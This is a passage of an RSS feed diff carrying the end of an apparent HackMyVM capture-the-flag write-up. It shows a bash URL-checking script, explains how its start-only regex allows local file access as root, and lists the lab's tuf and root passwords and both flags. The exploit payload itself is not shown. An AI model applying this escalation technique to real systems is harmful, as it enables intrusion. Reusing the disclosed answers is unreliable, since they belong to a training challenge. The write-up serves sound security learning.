+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">case</span> <span style="color:#e6db74">${</span>opt<span style="color:#e6db74">}</span> in
+</span></span><span style="display:flex;"><span>        u<span style="color:#f92672">)</span> input_url<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$OPTARG<span style="color:#e6db74">&#34;</span> ;;
+</span></span><span style="display:flex;"><span>        o<span style="color:#f92672">)</span> output_file<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$OPTARG<span style="color:#e6db74">&#34;</span>; use_file<span style="color:#f92672">=</span>true ;;
+</span></span><span style="display:flex;"><span>        <span style="color:#ae81ff">\?</span><span style="color:#f92672">)</span> exit <span style="color:#ae81ff">1</span> ;;
+</span></span><span style="display:flex;"><span>        :<span style="color:#f92672">)</span> exit <span style="color:#ae81ff">1</span> ;;
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">esac</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[[</span> ! <span style="color:#e6db74">&#34;</span>$input_url<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span>~ ^https://maze-sec.com/ <span style="color:#f92672">]]</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    exit <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[[</span> ! <span style="color:#e6db74">&#34;</span>$input_url<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span>~ $regex <span style="color:#f92672">]]</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    exit <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">((</span> RANDOM % <span style="color:#ae81ff">2</span> <span style="color:#f92672">))</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    result<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$input_url<span style="color:#e6db74"> is a good url.&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">else</span>
+</span></span><span style="display:flex;"><span>    result<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$input_url<span style="color:#e6db74"> is not a good url.&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$use_file<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span> true <span style="color:#f92672">]</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;</span>$result<span style="color:#e6db74">&#34;</span> &gt; <span style="color:#e6db74">&#34;</span>$output_file<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">else</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;</span>$result<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span></code></pre></div><p>The script validates that the supplied URL begins with <code>https://maze-sec.com/</code> and only contains alphanumeric characters and forward slashes.</p>
+<p>At first glance this appears safe, but the regular expression only validates the beginning of the supplied string. By abusing the validation, it is possible to access local resources instead of a remote URL.</p>
+<p>Since my exploit script was stored in /tmp, I changed to that directory before running it</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cd /tmp
+</span></span></code></pre></div><p>Executing the crafted payload resulted in arbitrary file access as root and ultimately provided access to the root password.</p>
+<p><img alt="Privilege Escalation" loading="lazy" src="/images/hmv/yuan112/exp_to_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>tuf:KQNPHFqG6mJHcYJossIe
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:OArZQcW05k5QmPX8lKQ7
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{user-b1e12c74f19aac8e57f6fca1ff472905}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{root-538dc127225a0c97b060b1ff9570390a}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
